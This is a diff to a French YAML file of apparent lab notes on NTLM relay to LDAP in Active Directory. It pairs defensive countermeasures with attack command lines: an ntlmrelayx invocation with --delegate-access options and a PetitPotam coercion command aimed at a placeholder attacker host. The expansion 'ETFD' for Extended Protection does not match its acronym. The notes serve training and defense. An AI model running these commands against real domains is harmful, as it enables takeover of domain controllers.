@@ -103,5 +103,5 @@ sections:
       - "**Parade** : exiger la signature LDAP et la liaison de canal LDAP, activer la signature SMB, ETFD (Extended Protection for Authentication) sur les services HTTP, et couper la coercition (arrêter le spooler sur les DC)."
   - titre: Outils
     points:
-      - "`ntlmrelayx.py -t ldap://dc.domaine.lab --delegate-access --no-dump`."
+      - "`ntlmrelayx.py -t ldap://dc01.domaine.lab --delegate-access --no-dump --no-da --no-acl` — `--delegate-target utilisateur` délègue à un compte précis au lieu d'en créer un ; `--no-smb-server` si le port 445 est déjà servi ailleurs."
       - "Côté coercition : `PetitPotam.py -d domaine.lab -u user -p mdp attacker.domaine.lab dc.domaine.lab`, ou `printerbug.py`."
